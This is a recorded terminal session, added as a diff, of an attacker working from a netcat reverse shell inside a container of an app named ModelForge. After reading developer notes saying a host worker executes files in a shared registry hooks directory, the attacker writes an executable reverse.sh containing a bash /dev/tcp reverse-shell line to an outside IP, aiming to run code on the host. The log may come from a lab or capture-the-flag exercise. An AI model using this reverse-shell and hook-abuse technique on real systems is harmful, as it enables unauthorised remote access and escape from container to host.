@@ -1,0 +1,56 @@
+Script started on 2026-12-04 07:54:07+03:00 [COMMAND="rlwrap nc -nlvp 6047" TERM="xterm-256color" TTY="/dev/pts/3" COLUMNS="119" LINES="29"]
+[?2004hlistening on [any] 6047 ...
+[Kconnect to [172.17.174.54] from (UNKNOWN) [172.17.160.1] 56323
+0[K0[K0c643479bfc1:/srv/app$ [K0c643479bfc1:/srv/app$ [K[?2004h0c643479bfc1:/srv/app$ cd regi  [Ksr[Ktry[?2004l[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[K[?2004hcd registry
+[Kc[Kc[Kcd registry
+0c643479bfc1:/srv/app/registry$ [K0c643479bfc1:/srv/app/registry$ [K[?2004h0c643479bfc1:/srv/app/registry$ ls[?2004l[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[K[?2004hls
+[Kl[Kl[Kls
+[1;34mhooks[m      [0;0mnotes.txt[m
+0c643479bfc1:/srv/app/registry$ [K0c643479bfc1:/srv/app/registry$ [K[?2004h0c643479bfc1:/srv/app/registry$ cat notes.txt[?2004l[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[K[?2004hcat notes.txt
+[Kcat notes.txt
+ModelForge — dev notes
+
+Registry validation moved out of the API container (was crashing the API when
+a model failed to load). The validation worker on the host now picks up
+anything dropped in the shared registry hooks dir. Convenient for now — we can
+drop debug scripts in there without rebuilding the container.
+
+TODO: lock this down before GA
+    — dotwut
+0[K0[K0c643479bfc1:/srv/app/registry$ [K0c643479bfc1:/srv/app/registry$ [K[?2004h0c643479bfc1:/srv/app/registry$ [7mecho "#!/bin/bash" > reverse.sh[27m[?2004l[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[K[?2004hecho "#!/bin/bash" > reverse.sh
+[Ke[Ke[Kecho "#!/bin/bash" > reverse.sh
+bash: !/bin/bash: event not found
+0c643479bfc1:/srv/app/registry$ [K0c643479bfc1:/srv/app/registry$ [K[?2004h0c643479bfc1:/srv/app/registry$ cd hooks[?2004l[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[K[?2004hcd hooks
+[Kcd hooks
+[K0c643479bfc1:/srv/app/registry/hooks$ [K0c643479bfc1:/srv/app/registry/hooks$ [K[?2004h0c643479bfc1:/srv/app/registry/hooks$ [7mecho "#!/bin/bash" > reverse.sh[27m[?2004l[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[K[?2004hecho "#!/bin/bash" > reverse.sh
+[Ke[Ke[Kecho "#!/bin/bash" > reverse.sh
+bash: !/bin/bash: event not found
+0c643479bfc1:/srv/app/registry/hooks$ [K0c643479bfc1:/srv/app/registry/hooks$ [K[?2004h0c643479bfc1:/srv/app/registry/hooks$ ls[?2004l[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[K[?2004hls
+[Kls
+[K0c643479bfc1:/srv/app/registry/hooks$ [K0c643479bfc1:/srv/app/registry/hooks$ [K^[[201~[?2004h0c643479bfc1:/srv/app/registry/hooks$ [7mecho '#!/bin/bash' > reverse.sh[27m[?2004l[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[K[?2004hecho '#!/bin/bash' > reverse.sh
+[Ke[Ke[Kecho '#!/bin/bash' > reverse.sh
+0c643479bfc1:/srv/app/registry/hooks$ [K0c643479bfc1:/srv/app/registry/hooks$ [K[?2004h0c643479bfc1:/srv/app/registry/hooks$ ls[?2004l[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[K[?2004hls
+[Kls
+[K[1;32mreverse.sh[m
+0c643479bfc1:/srv/app/registry/hooks$ [K0c643479bfc1:/srv/app/registry/hooks$ [K[?2004h0c643479bfc1:/srv/app/registry/hooks$ cat reverse.sh[?2004l[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[K[?2004hcat reverse.sh
+[Kcat reverse.sh
+[K#!/bin/bash
+0c643479bfc1:/srv/app/registry/hooks$ [K0c643479bfc1:/srv/app/registry/hooks$ [K[?2004h0c643479bfc1:/srv/app/registry/hooks$ [7mecho '/bin/bash -i >& /dev/tcp/192.168.133.65/8008 0>&1' >> reverse.sh[27m[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[?2004l[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[K[?2004hecho '/bin/bash -i >& /dev/tcp/192.168.133.65/8008 0>&1' >> reverse.sh
+[K[K[K<>& /dev/tcp/192.168.133.65/8008 0>&1' >> reverse.sh
+0c643479bfc1:/srv/app/registry/hooks$ [K0c643479bfc1:/srv/app/registry/hooks$ [K[?2004h0c643479bfc1:/srv/app/registry/hooks$ cat reverse.sh[?2004l[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[K[?2004hcat reverse.sh
+[Kc[Kc[Kcat reverse.sh
+#!/bin/bash
+/bin/bash -i >& /dev/tcp/192.168.133.65/8008 0>&1
+0c643479bfc1:/srv/app/registry/hooks$ [K0c643479bfc1:/srv/app/registry/hooks$ [K[?2004h0c643479bfc1:/srv/app/registry/hooks$ ls -l[?2004l[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[K[?2004hls -l
+[Kls -l
+[Ktotal 4
+-rwxr-xr-x    1 app      app             62 Dec  4 05:00 [1;32mreverse.sh[m
+0c643479bfc1:/srv/app/registry/hooks$ [K0c643479bfc1:/srv/app/registry/hooks$ [K[?2004h0c643479bfc1:/srv/app/registry/hooks$ chmod +x reverse.sh[?2004l[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[K[?2004hchmod +x reverse.sh
+[Kchmod +x reverse.sh
+[K0c643479bfc1:/srv/app/registry/hooks$ [K0c643479bfc1:/srv/app/registry/hooks$ [K[?2004h0c643479bfc1:/srv/app/registry/hooks$ ls -l[?2004l[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[K[?2004hls -l
+[Kls -l
+[Ktotal 4
+-rwxr-xr-x    1 app      app             62 Dec  4 05:00 [1;32mreverse.sh[m
+0c643479bfc1:/srv/app/registry/hooks$ [K0c643479bfc1:/srv/app/registry/hooks$ [?2004l
+
+Script done on 2026-12-04 08:16:26+03:00 [COMMAND_EXIT_CODE="0"]
